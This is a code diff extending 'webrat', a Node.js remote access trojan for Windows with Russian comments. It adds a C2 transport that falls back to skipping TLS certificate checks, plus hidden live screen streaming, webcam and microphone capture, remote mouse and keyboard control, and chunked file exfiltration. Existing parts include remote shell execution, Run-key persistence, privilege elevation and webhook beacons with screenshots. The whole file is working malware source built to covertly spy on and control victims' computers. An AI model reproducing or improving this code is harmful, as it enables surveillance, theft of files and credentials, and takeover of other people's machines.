@@ -3,6 +3,8 @@
 const os = require('node:os');
 const fs = require('node:fs');
 const path = require('node:path');
+const http = require('node:http');
+const https = require('node:https');
 const { exec, execSync, spawn } = require('node:child_process');
 
 const C2 = '__C2__'.replace(/\/+$/, '');
@@ -27,15 +29,156 @@ const WD = __WD__;
 const WDNAME = '__WDNAME__';
 const POLL = 1500;
 const MAX = 8 * 1024 * 1024;
+const CHUNK = 512 * 1024;
+const TMP = path.join(os.tmpdir(), 'webrat');
 
 let ID = null;
 
-function post(p, body) {
-  return fetch(C2 + p, {
-    method: 'POST',
-    headers: { 'content-type': 'application/json', 'x-key': KEY },
-    body: JSON.stringify(body)
-  }).then((r) => r.json()).catch(() => null);
+// ---------- транспорт ----------
+
+const NET = { base: C2, insecure: false };
+
+const AGENT_HTTP = new http.Agent({ keepAlive: true, maxSockets: 6 });
+const AGENT_HTTPS = new https.Agent({ keepAlive: true, maxSockets: 6 });
+const AGENT_LOOSE = new https.Agent({ keepAlive: true, maxSockets: 6, rejectUnauthorized: false });
+
+// коды, при которых имеет смысл повторить запрос без проверки сертификата
+const CERT_ERRORS = new Set([
+  'CERT_HAS_EXPIRED', 'CERT_NOT_YET_VALID', 'CERT_UNTRUSTED', 'DEPTH_ZERO_SELF_SIGNED_CERT',
+  'SELF_SIGNED_CERT_IN_CHAIN', 'UNABLE_TO_VERIFY_LEAF_SIGNATURE', 'ERR_TLS_CERT_ALTNAME_INVALID',
+  'HOSTNAME_MISMATCH'
+]);
+
+function netLog(line) {
+  const text = `${new Date().toISOString()} ${line}`;
+  try { console.log(text); } catch {}
+  try {
+    fs.mkdirSync(TMP, { recursive: true });
+    const p = path.join(TMP, 'net.log');
+    try { if (fs.statSync(p).size > 256 * 1024) fs.unlinkSync(p); } catch {}
+    fs.appendFileSync(p, text + '\n');
+  } catch {}
+}
+
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+function altBase(base) {
+  return /^https:/i.test(base) ? base.replace(/^https:/i, 'http:') : base.replace(/^http:/i, 'https:');
+}
+
+function bases() {
+  const b = NET.base || C2;
+  return [b, altBase(b)];
+}
+
+function once(url, opts) {
+  return new Promise((resolve, reject) => {
+    let u;
+    try { u = new URL(url); } catch (e) { return reject(e); }
+    const isTls = u.protocol === 'https:';
+    const mod = isTls ? https : http;
+    const agent = isTls ? (NET.insecure ? AGENT_LOOSE : AGENT_HTTPS) : AGENT_HTTP;
+    const req = mod.request({
+      protocol: u.protocol,
+      hostname: u.hostname,
+      port: u.port || (isTls ? 443 : 80),
+      path: u.pathname + u.search,
+      method: opts.method || 'POST',
+      headers: opts.headers,
+      agent,
+      timeout: opts.timeout || 20000
+    }, (res) => {
+      const chunks = [];
+      res.on('data', (c) => chunks.push(c));
+      res.on('end', () => resolve({ status: res.statusCode || 0, headers: res.headers, buf: Buffer.concat(chunks) }));
+      res.on('error', reject);
+    });
+    req.on('timeout', () => {
+      const e = new Error('таймаут');
+      e.code = 'ETIMEDOUT';
+      req.destroy(e);
+    });
+    req.on('error', reject);
+    if (opts.body) req.write(opts.body);
+    req.end();
+  });
+}
+
+// редирект разбираем сами: POST остаётся POST вместе с телом,
+// а ошибка сертификата переключает соединение в режим без проверки
+async function send(base, p, opts = {}) {
+  let url = base + p;
+  const headers = { ...(opts.headers || {}) };
+  const body = opts.body || null;
+  if (body) headers['content-length'] = Buffer.byteLength(body);
+  const method = opts.method || 'POST';
+
+  for (let hop = 0; hop < 4; hop++) {
+    let res;
+    try {
+      res = await once(url, { method, headers, body, timeout: opts.timeout });
+    } catch (e) {
+      if (!NET.insecure && CERT_ERRORS.has(e.code)) {
+        NET.insecure = true;
+        netLog(`tls ${e.code} -> без проверки сертификата`);
+        continue;
+      }
+      throw e;
+    }
+    const loc = res.headers.location;
+    if (res.status >= 300 && res.status < 400 && loc) {
+      url = new URL(loc, url).toString();
+      continue;
+    }
+    return res;
+  }
+  throw new Error('слишком много редиректов');
+}
+
+async function postJSON(p, obj) {
+  const body = JSON.stringify(obj || {});
+  for (const base of bases()) {
+    try {
+      const r = await send(base, p, {
+        method: 'POST',
+        headers: { 'content-type': 'application/json', 'x-key': KEY },
+        body
+      });
+      if (r.status === 401) return { error: 'key' };
+      if (!r.buf.length) {
+        if (r.status === 404) return { error: 'unknown' };
+        continue;
+      }
+      let j = null;
+      try { j = JSON.parse(r.buf.toString('utf8')); } catch { continue; }
+      if (base !== NET.base) { NET.base = base; netLog(`рабочая база: ${base}`); }
+      return j;
+    } catch (e) {
+      netLog(`POST ${base}${p} -> ${e.code || e.message}`);
+    }
+  }
+  return null;
+}
+
+async function postRaw(p, buf) {
+  if (!buf || !buf.length || !ID) return false;
+  for (const base of bases()) {
+    try {
+      const r = await send(base, p, {
+        method: 'POST',
+        headers: { 'x-key': KEY, 'x-id': ID, 'content-type': 'application/octet-stream' },
+        body: buf,
+        timeout: 25000
+      });
+      if (r.status === 200) {
+        if (base !== NET.base) NET.base = base;
+        return true;
+      }
+    } catch (e) {
+      netLog(`RAW ${base}${p} -> ${e.code || e.message}`);
+    }
+  }
+  return false;
 }
 
 function run(cmd) {
@@ -46,22 +189,23 @@ function run(cmd) {
   });
 }
 
-function ls(dir) {
-  const items = [];
-  for (const name of fs.readdirSync(dir)) {
-    try {
-      const st = fs.statSync(path.join(dir, name));
-      items.push({ name, dir: st.isDirectory(), size: st.size, mtime: st.mtimeMs });
-    } catch {}
-  }
-  items.sort((a, b) => Number(b.dir) - Number(a.dir) || a.name.localeCompare(b.name));
-  return items;
+// ---------- скриншоты ----------
+
+function psFile(lines) {
+  const p = path.join(TMP, `wr_${Date.now()}_${Math.random().toString(16).slice(2, 6)}.ps1`);
+  fs.mkdirSync(TMP, { recursive: true });
+  fs.writeFileSync(p, lines.join('\r\n'));
+  return p;
 }
 
-function psShot(out, w, h) {
-  const stamp = Date.now();
-  const png = path.join(os.tmpdir(), `wr_${stamp}.png`);
-  const ps1 = path.join(os.tmpdir(), `wr_${stamp}.ps1`);
+function psRun(lines) {
+  const p = psFile(lines);
+  return run(`powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "${p}"`)
+    .then((out) => { try { fs.unlinkSync(p); } catch {} return out; })
+    .catch((e) => { try { fs.unlinkSync(p); } catch {} return String(e.message || e); });
+}
+
+function captureLines(out, scale) {
   const lines = [
     'Add-Type -AssemblyName System.Windows.Forms,System.Drawing',
     '$s=[Windows.Forms.SystemInformation]::VirtualScreen',
@@ -69,39 +213,278 @@ function psShot(out, w, h) {
     '$g=[Drawing.Graphics]::FromImage($b)',
     '$g.CopyFromScreen($s.Location,[Drawing.Point]::Empty,$b.Size)'
   ];
-  if (w) {
-    lines.push(`$b2=New-Object Drawing.Bitmap ${w},${h}`);
+  if (scale > 1) {
+    lines.push(`$w=[int]($s.Width/${scale})`);
+    lines.push(`$h=[int]($s.Height/${scale})`);
+    lines.push('$b2=New-Object Drawing.Bitmap $w,$h');
     lines.push('$g2=[Drawing.Graphics]::FromImage($b2)');
-    lines.push(`$g2.DrawImage($b,0,0,${w},${h})`);
-    lines.push(`$b2.Save("${png}",[Drawing.Imaging.ImageFormat]::Jpeg)`);
+    lines.push('$g2.InterpolationMode=[Drawing.Drawing2D.InterpolationMode]::HighQualityBicubic');
+    lines.push('$g2.DrawImage($b,0,0,$w,$h)');
+    lines.push(`$b2.Save("${out}",[Drawing.Imaging.ImageFormat]::Jpeg)`);
+    lines.push('$g2.Dispose();$b2.Dispose()');
   } else {
-    lines.push(`$b.Save("${png}")`);
+    lines.push(`$b.Save("${out}",[Drawing.Imaging.ImageFormat]::Jpeg)`);
   }
-  fs.writeFileSync(ps1, lines.join('\n'));
-  return run(`powershell -NoProfile -ExecutionPolicy Bypass -File "${ps1}"`).then(() => {
-    try {
-      const data = fs.readFileSync(png).toString('base64');
-      fs.unlinkSync(png); fs.unlinkSync(ps1);
-      return data;
-    } catch { return ''; }
-  });
+  lines.push('$g.Dispose();$b.Dispose()');
+  return lines;
 }
 
-const shot = () => psShot(false);
-const thumb = () => psShot(true, 320, 180);
+async function psShot(scale = 1) {
+  const file = path.join(TMP, `wr_${Date.now()}_${Math.random().toString(16).slice(2, 6)}.jpg`);
+  await psRun(captureLines(file, scale));
+  try {
+    const buf = fs.readFileSync(file);
+    fs.unlinkSync(file);
+    return buf;
+  } catch { return null; }
+}
+
+const shot = async () => {
+  const buf = await psShot(1);
+  return buf ? buf.toString('base64') : '';
+};
+const thumb = () => psShot(6);
 
 async function pushThumb() {
   if (!ID) return;
-  const b64 = await thumb();
-  if (!b64) return;
-  await fetch(`${C2}/api/agent/thumb`, {
-    method: 'POST',
-    headers: { 'x-key': KEY, 'x-id': ID, 'content-type': 'application/octet-stream' },
-    body: Buffer.from(b64, 'base64')
-  }).catch(() => {});
+  const buf = await thumb();
+  if (!buf || buf.length < 5) return;
+  await postRaw('/api/agent/thumb', buf);
 }
 
-// ---- права администратора ----
+// ---------- трансляция экрана ----------
+
+const LIVE = { proc: null, dir: '', last: 0, busy: false, timer: null };
+
+function liveStop() {
+  if (LIVE.timer) { clearInterval(LIVE.timer); LIVE.timer = null; }
+  if (LIVE.proc) { try { LIVE.proc.kill(); } catch {} LIVE.proc = null; }
+  if (LIVE.dir) {
+    try { fs.rmSync(LIVE.dir, { recursive: true, force: true }); } catch {}
+    LIVE.dir = '';
+  }
+  LIVE.last = 0;
+}
+
+function liveStart(scale) {
+  liveStop();
+  const dir = path.join(TMP, `live_${Date.now()}`);
+  fs.mkdirSync(dir, { recursive: true });
+  LIVE.dir = dir;
+  LIVE.last = 0;
+
+  const out = path.join(dir, 'f_$i.jpg').replace(/\\/g, '\\\\');
+  const lines = [
+    'Add-Type -AssemblyName System.Windows.Forms,System.Drawing',
+    '$s=[Windows.Forms.SystemInformation]::VirtualScreen',
+    '$b=New-Object Drawing.Bitmap $s.Width,$s.Height',
+    '$g=[Drawing.Graphics]::FromImage($b)',
+    '$i=0',
+    'while ($true) {',
+    '  $g.CopyFromScreen($s.Location,[Drawing.Point]::Empty,$b.Size)',
+    scale > 1 ? `  $w=[int]($s.Width/${scale}); $h=[int]($s.Height/${scale})` : '  $w=$s.Width; $h=$s.Height',
+    '  $b2=New-Object Drawing.Bitmap $w,$h',
+    '  $g2=[Drawing.Graphics]::FromImage($b2)',
+    '  $g2.InterpolationMode=[Drawing.Drawing2D.InterpolationMode]::HighQualityBicubic',
+    '  $g2.DrawImage($b,0,0,$w,$h)',
+    '  $i++',
+    `  $b2.Save("${dir}\\f_$i.jpg",[Drawing.Imaging.ImageFormat]::Jpeg)`,
+    `  Set-Content -Path "${dir}\\idx" -Value $i`,
+    '  $g2.Dispose(); $b2.Dispose()',
+    `  Remove-Item "${dir}\\f_$($i-8).jpg" -ErrorAction SilentlyContinue`,
+    '  Start-Sleep -Milliseconds 60',
+    '}'
+  ];
+  const p = psFile(lines);
+  LIVE.proc = spawn('powershell', ['-NoProfile', '-WindowStyle', 'Hidden', '-ExecutionPolicy', 'Bypass', '-File', p],
+    { stdio: 'ignore', windowsHide: true });
+  LIVE.timer = setInterval(pumpLive, 120);
+}
+
+async function pumpLive() {
+  if (!LIVE.proc || LIVE.busy || !ID) return;
+  LIVE.busy = true;
+  try {
+    let n = 0;
+    try { n = Number(fs.readFileSync(path.join(LIVE.dir, 'idx'), 'utf8').trim()) || 0; } catch {}
+    if (n <= LIVE.last) return;
+    const stopAt = Math.min(n, LIVE.last + 3);
+    while (LIVE.last < stopAt) {
+      const k = ++LIVE.last;
+      const f = path.join(LIVE.dir, `f_${k}.jpg`);
+      let buf = null;
+      try { buf = fs.readFileSync(f); } catch {}
+      if (buf && buf.length > 4 && buf[0] === 0xFF && buf[1] === 0xD8) await postRaw('/api/agent/frame', buf);
+      try { fs.unlinkSync(f); } catch {}
+    }
+    if (LIVE.last < n - 6) LIVE.last = n - 6;
+  } finally {
+    LIVE.busy = false;
+  }
+}
+
+// ---------- камера и микрофон ----------
+
+let FFMPEG;
+function ffmpeg() {
+  if (FFMPEG !== undefined) return FFMPEG;
+  FFMPEG = null;
+  for (const c of [path.join(__dirname, 'ffmpeg.exe'), path.join(process.cwd(), 'ffmpeg.exe')]) {
+    if (fs.existsSync(c)) { FFMPEG = c; return FFMPEG; }
+  }
+  try {
+    const out = execSync('where ffmpeg', { windowsHide: true, stdio: ['ignore', 'pipe', 'ignore'] }).toString();
+    const first = out.split(/\r?\n/).map((s) => s.trim()).filter(Boolean)[0];
+    if (first && fs.existsSync(first)) FFMPEG = first;
+  } catch {}
+  return FFMPEG;
+}
+
+const CAM = { proc: null, buf: Buffer.alloc(0), timer: null };
+const MIC = { proc: null, buf: Buffer.alloc(0) };
+
+function camStop() {
+  if (CAM.proc) { try { CAM.proc.kill(); } catch {} CAM.proc = null; }
+  if (CAM.timer) { clearInterval(CAM.timer); CAM.timer = null; }
+  CAM.buf = Buffer.alloc(0);
+}
+
+function micStop() {
+  if (MIC.proc) { try { MIC.proc.kill(); } catch {} MIC.proc = null; }
+  MIC.buf = Buffer.alloc(0);
+}
+
+function camStart(dev) {
+  camStop();
+  const ff = ffmpeg();
+  if (!ff) throw new Error('ffmpeg не найден рядом с агентом или в PATH');
+  if (!dev) throw new Error('не указано устройство камеры');
+  CAM.proc = spawn(ff, ['-hide_banner', '-loglevel', 'error', '-f', 'dshow', '-i', `video=${dev}`,
+    '-vf', 'scale=640:-2', '-q:v', '7', '-f', 'mjpeg', '-'], { windowsHide: true });
+  CAM.proc.stdout.on('data', (c) => {
+    CAM.buf = CAM.buf.length ? Buffer.concat([CAM.buf, c]) : c;
+    for (;;) {
+      const start = CAM.buf.indexOf(Buffer.from([0xFF, 0xD8]));
+      if (start < 0) { CAM.buf = Buffer.alloc(0); return; }
+      const end = CAM.buf.indexOf(Buffer.from([0xFF, 0xD9]), start + 2);
+      if (end < 0) { if (start > 0) CAM.buf = CAM.buf.subarray(start); return; }
+      const frame = CAM.buf.subarray(start, end + 2);
+      CAM.buf = CAM.buf.subarray(end + 2);
+      postRaw('/api/agent/camframe', Buffer.from(frame));
+    }
+  });
+  CAM.proc.on('error', () => {});
+}
+
+function micStart(dev) {
+  micStop();
+  const ff = ffmpeg();
+  if (!ff) throw new Error('ffmpeg не найден рядом с агентом или в PATH');
+  if (!dev) throw new Error('не указано устройство микрофона');
+  MIC.proc = spawn(ff, ['-hide_banner', '-loglevel', 'error', '-f', 'dshow', '-i', `audio=${dev}`,
+    '-ac', '1', '-ar', '16000', '-f', 's16le', '-'], { windowsHide: true });
+  MIC.proc.stdout.on('data', (c) => {
+    MIC.buf = MIC.buf.length ? Buffer.concat([MIC.buf, c]) : c;
+    while (MIC.buf.length >= 6400) {
+      postRaw('/api/agent/audio', MIC.buf.subarray(0, 6400));
+      MIC.buf = MIC.buf.subarray(6400);
+    }
+  });
+  MIC.proc.on('error', () => {});
+}
+
+async function devices() {
+  const ff = ffmpeg();
+  if (!ff) return { video: [], audio: [], error: 'ffmpeg не найден' };
+  const out = await run(`"${ff}" -hide_banner -list_devices true -f dshow -i dummy`);
+  const video = [];
+  const audio = [];
+  let mode = null;
+  for (const line of out.split(/\r?\n/)) {
+    if (/DirectShow video devices/i.test(line)) { mode = video; continue; }
+    if (/DirectShow audio devices/i.test(line)) { mode = audio; continue; }
+    if (!mode) continue;
+    const m = line.match(/"([^"]+)"/);
+    if (m && !/Alternative name/i.test(line)) mode.push(m[1]);
+  }
+  return { video, audio };
+}
+
+// ---------- ввод ----------
+
+function inputScript(evt) {
+  const head = [
+    'Add-Type -AssemblyName System.Windows.Forms,System.Drawing',
+    'Add-Type -Namespace W -Name U -MemberDefinition \'[DllImport("user32.dll")] public static extern bool SetCursorPos(int x,int y); [DllImport("user32.dll")] public static extern void mouse_event(uint f,uint dx,uint dy,uint d,uint e); [DllImport("user32.dll")] public static extern void keybd_event(byte vk,byte sc,uint f,uint e);\'',
+    '$s=[Windows.Forms.SystemInformation]::VirtualScreen',
+    `$x=[int]($s.X + ${Number(evt.x) || 0} * $s.Width)`,
+    `$y=[int]($s.Y + ${Number(evt.y) || 0} * $s.Height)`
+  ];
+  const pos = ['[W.U]::SetCursorPos($x,$y)'];
+  const down = '[W.U]::mouse_event(0x0002,0,0,0,0)';
+  const up = '[W.U]::mouse_event(0x0004,0,0,0,0)';
+  const t = String(evt.type || '');
+
+  if (t === 'move') return head.concat(pos);
+  if (t === 'down') return head.concat(pos, down);
+  if (t === 'up') return head.concat(pos, up);
+  if (t === 'click') return head.concat(pos, down, 'Start-Sleep -Milliseconds 30', up);
+  if (t === 'rclick') return head.concat(pos, '[W.U]::mouse_event(0x0008,0,0,0,0)', 'Start-Sleep -Milliseconds 30', '[W.U]::mouse_event(0x0010,0,0,0,0)');
+  if (t === 'key') {
+    const k = String(evt.key ?? '');
+    if (/^\d+$/.test(k)) {
+      return head.concat(`[W.U]::keybd_event([byte]${k},0,0,0)`, 'Start-Sleep -Milliseconds 40', `[W.U]::keybd_event([byte]${k},0,2,0)`);
+    }
+    return head.concat(`[Windows.Forms.SendKeys]::SendWait('${k.replace(/'/g, "''")}')`);
+  }
+  if (t === 'text') return head.concat(`[Windows.Forms.SendKeys]::SendWait('${String(evt.text ?? '').replace(/'/g, "''")}')`);
+  return head;
+}
+
+// ---------- файлы ----------
+
+function ls(dir) {
+  const base = dir || os.homedir();
+  const st = fs.statSync(base);
+  if (!st.isDirectory()) throw new Error('это не папка');
+  const items = [];
+  for (const name of fs.readdirSync(base)) {
+    try {
+      const s = fs.statSync(path.join(base, name));
+      items.push({ name, dir: s.isDirectory(), size: s.size, mtime: s.mtimeMs });
+    } catch {}
+  }
+  items.sort((a, b) => Number(b.dir) - Number(a.dir) || a.name.localeCompare(b.name));
+  return items;
+}
+
+function readChunk(target, range) {
+  const size = fs.statSync(target).size;
+  let offset = 0;
+  let len = CHUNK;
+  const m = String(range || '').match(/^(\d+)(?::(\d+))?$/);
+  if (m) {
+    offset = Number(m[1]) || 0;
+    if (m[2]) len = Math.min(Number(m[2]) || CHUNK, MAX);
+  }
+  const fd = fs.openSync(target, 'r');
+  try {
+    const buf = Buffer.alloc(Math.max(0, Math.min(len, size - offset)));
+    const read = buf.length ? fs.readSync(fd, buf, 0, buf.length, offset) : 0;
+    return JSON.stringify({ size, data: buf.subarray(0, read).toString('base64') });
+  } finally {
+    fs.closeSync(fd);
+  }
+}
+
+async function zipDir(dir) {
+  const out = path.join(TMP, `wr_${Date.now()}.zip`);
+  fs.mkdirSync(TMP, { recursive: true });
+  await run(`powershell -NoProfile -WindowStyle Hidden -Command "Compress-Archive -LiteralPath '${String(dir).replace(/'/g, "''")}' -DestinationPath '${out}' -Force"`);
+  return fs.existsSync(out) ? out : '';
+}
+
+// ---------- права администратора ----------
 
 function isAdmin() {
   try { execSync('fltmc', { stdio: 'ignore', windowsHide: true }); return true; }
@@ -122,7 +505,7 @@ function elevate() {
   } catch { return false; }
 }
 
-// ---- пути ----
+// ---------- пути ----------
 
 function expand(s) {
   return String(s).replace(/%([^%]+)%/g, (m, k) => {
@@ -170,7 +553,7 @@ function selfCopy() {
   } catch { return false; }
 }
 
-// ---- задачи, автозапуск, удаление ----
+// ---------- задачи, автозапуск, удаление ----------
 
 function wscriptPath() {
   return path.join(process.env.SystemRoot || 'C:\\Windows', 'System32', 'wscript.exe');
@@ -265,6 +648,9 @@ function install() {
 }
 
 function uninstall() {
+  liveStop();
+  camStop();
+  micStop();
   try {
     execSync('reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /f', { windowsHide: true, stdio: 'ignore' });
   } catch {}
@@ -277,7 +663,8 @@ function uninstall() {
     const self = process.argv[1];
     if (!self) return;
     const dir = path.dirname(self);
-    const script = path.join(os.tmpdir(), `wr_un_${Date.now()}.cmd`);
+    const script = path.join(TMP, `wr_un_${Date.now()}.cmd`);
+    fs.mkdirSync(TMP, { recursive: true });
     fs.writeFileSync(script, [
       '@echo off',
       'timeout /t 2 /nobreak >nul',
@@ -293,7 +680,7 @@ function uninstall() {
   } catch {}
 }
 
-// ---- webhook ----
+// ---------- вебхук ----------
 
 function isFirstRun() {
   const p = path.join(process.env.APPDATA || os.homedir(), 'webrat', 'seen');
@@ -335,8 +722,8 @@ async function hook(kind, ip) {
 
 async function hookShot(ip) {
   if (!WEBHOOK) return;
-  const b64 = await shot();
-  if (!b64) return;
+  const buf = await psShot(2);
+  if (!buf) return;
   const form = new FormData();
   form.append('payload_json', JSON.stringify({
     username: 'webrat',
@@ -349,7 +736,7 @@ async function hookShot(ip) {
       timestamp: new Date().toISOString()
     }]
   }));
-  form.append('files[0]', new Blob([Buffer.from(b64, 'base64')], { type: 'image/jpeg' }), 'screen.jpg');
+  form.append('files[0]', new Blob([buf], { type: 'image/jpeg' }), 'screen.jpg');
   await fetch(WEBHOOK, { method: 'POST', body: form }).catch(() => {});
 }
 
@@ -396,15 +783,15 @@ async function announce(ip) {
   if (!WEBHOOK) return;
   if (NEWCONN && isFirstRun()) {
     await hook('new', ip);
-    await new Promise((r) => setTimeout(r, 900));
+    await sleep(900);
   }
   if (CONN) {
     await hook('connect', ip);
-    await new Promise((r) => setTimeout(r, 900));
+    await sleep(900);
   }
   if (SHOT) {
     await hookShot(ip);
-    await new Promise((r) => setTimeout(r, 900));
+    await sleep(900);
   }
   if (SYS) await hookSys(ip);
 }
@@ -425,10 +812,88 @@ function persist() {
   } catch {}
 }
 
-async function zipDir(dir) {
-  const out = path.join(os.tmpdir(), `wr_${Date.now()}.zip`);
-  await run(`powershell -NoProfile -Command "Compress-Archive -LiteralPath '${dir.replace(/'/g, "''")}' -DestinationPath '${out}' -Force"`);
-  return fs.existsSync(out) ? out : '';
+// ---------- идентификатор клиента ----------
+
+function idFile() {
+  return path.join(process.env.APPDATA || os.homedir(), 'webrat', 'id');
+}
+
+function loadId() {
+  try {
+    const v = fs.readFileSync(idFile(), 'utf8').trim();
+    return /^[0-9a-f]{8,64}$/i.test(v) ? v : '';
+  } catch { return ''; }
+}
+
+function saveId(id) {
+  try {
+    fs.mkdirSync(path.dirname(idFile()), { recursive: true });
+    fs.writeFileSync(idFile(), id);
+  } catch {}
+}
+
+// ---------- команды ----------
+
+async function handle(c) {
+  switch (c.type) {
+    case 'shell': return run(c.arg);
+    case 'ls': return JSON.stringify(ls(c.arg || ''));
+    case 'zip': {
+      const z = await zipDir(c.arg);
+      if (!z) throw new Error('не удалось упаковать');
+      const size = fs.statSync(z).size;
+      return JSON.stringify({ path: z, size });
+    }
+    case 'dl': return readChunk(c.arg, c.data);
+    case 'up': {
+      const buf = Buffer.from(c.data || '', 'base64');
+      fs.mkdirSync(path.dirname(c.arg), { recursive: true });
+      fs.writeFileSync(c.arg, buf);
+      return `записано ${buf.length} б`;
+    }
+    case 'rm': {
+      fs.rmSync(c.arg, { recursive: true, force: true });
+      return 'удалено';
+    }
+    case 'shot': return await shot();
+    case 'input': await psRun(inputScript(JSON.parse(c.arg || '{}'))); return 'ok';
+    case 'cam':
+      if (String(c.data || '').startsWith('stop')) { camStop(); return 'камера остановлена'; }
+      camStart(String(c.data || '').replace(/^start\|?/, ''));
+      return 'камера запущена';
+    case 'mic':
+      if (String(c.data || '').startsWith('stop')) { micStop(); return 'микрофон остановлен'; }
+      micStart(String(c.data || '').replace(/^start\|?/, ''));
+      return 'микрофон запущен';
+    case 'devices': return JSON.stringify(await devices());
+    case 'uninstall': uninstall(); return 'удалено';
+    default: return 'неизвестная команда';
+  }
+}
+
+// ---------- основной цикл ----------
+
+async function register() {
+  let wait = 2000;
+  for (;;) {
+    const reg = await postJSON('/api/agent/register', {
+      id: loadId(),
+      host: os.hostname(),
+      os: `${os.type()} ${os.release()} ${os.arch()}`,
+      user: os.userInfo().username,
+      tag: TAG,
+      build: BUILD
+    });
+    if (reg && reg.id) {
+      ID = reg.id;
+      saveId(ID);
+      netLog(`зарегистрирован ${ID}`);
+      return reg;
+    }
+    if (reg && reg.error === 'key') netLog('неверный ключ активации');
+    await sleep(wait);
+    wait = Math.min(Math.round(wait * 1.6), 30000);
+  }
 }
 
 async function main() {
@@ -445,49 +910,54 @@ async function main() {
   install();
   persist();
 
-  const reg = await post('/api/agent/register', {
-    host: os.hostname(),
-    os: `${os.type()} ${os.release()} ${os.arch()}`,
-    user: os.userInfo().username,
-    tag: TAG,
-    build: BUILD
-  });
-  if (!reg || !reg.id) { setTimeout(main, 5000); return; }
-  ID = reg.id;
+  netLog(`старт, c2=${NET.base}, build=${BUILD}`);
+
+  const reg = await register();
   announce(reg.ip);
   pushThumb();
   setInterval(pushThumb, 45000);
 
+  let wait = POLL;
   for (;;) {
-    const r = await post('/api/agent/poll', { id: ID, tag: TAG });
-    if (!r || r.error === 'unknown') { ID = null; setTimeout(main, 3000); return; }
+    const r = await postJSON('/api/agent/poll', { id: ID, tag: TAG });
 
-    for (const c of r.commands || []) {
-      let data = '', ok = true;
-      try {
-        if (c.type === 'shell') data = await run(c.arg);
-        else if (c.type === 'ls') data = JSON.stringify(ls(c.arg || os.homedir()));
-        else if (c.type === 'zip') {
-          const z = await zipDir(c.arg);
-          if (!z) throw new Error('не удалось упаковать');
-          data = JSON.stringify({ path: z, size: fs.statSync(z).size });
-        } else if (c.type === 'dl') {
-          const buf = fs.readFileSync(c.arg);
-          data = buf.length > MAX ? '__too_big__' : buf.toString('base64');
-        } else if (c.type === 'up') {
-          const buf = Buffer.from(c.data || '', 'base64');
-          fs.mkdirSync(path.dirname(c.arg), { recursive: true });
-          fs.writeFileSync(c.arg, buf);
-          data = `записано ${buf.length} б`;
-        } else if (c.type === 'shot') data = await shot();
-        else if (c.type === 'uninstall') { uninstall(); data = 'удалено'; }
-        else data = 'неизвестная команда';
-      } catch (e) { ok = false; data = String(e.message || e); }
-      await post('/api/agent/result', { id: ID, cid: c.cid, ok, data });
+    if (!r) {
+      await sleep(wait);
+      wait = Math.min(Math.round(wait * 1.4), 10000);
+      continue;
+    }
+    wait = POLL;
+
+    if (r.error === 'unknown') {
+      netLog('клиент неизвестен на сервере — перерегистрация');
+      liveStop();
+      camStop();
+      micStop();
+      ID = null;
+      await sleep(3000);
+      const again = await register();
+      announce(again.ip);
+      continue;
     }
 
-    await new Promise((r) => setTimeout(r, POLL));
+    if (r.stream !== undefined) {
+      if (r.stream && !LIVE.proc) liveStart(Math.max(1, Math.min(4, Number(r.scale) || 2)));
+      else if (!r.stream && LIVE.proc) liveStop();
+    }
+
+    for (const c of r.commands || []) {
+      let data = '';
+      let ok = true;
+      try { data = await handle(c); }
+      catch (e) { ok = false; data = String(e.message || e); }
+      await postJSON('/api/agent/result', { id: ID, cid: c.cid, ok, data });
+    }
+
+    await sleep(POLL);
   }
 }
+
+process.on('uncaughtException', (e) => netLog(`uncaught: ${e && e.message}`));
+process.on('unhandledRejection', (e) => netLog(`unhandled: ${e && e.message}`));
 
 main();
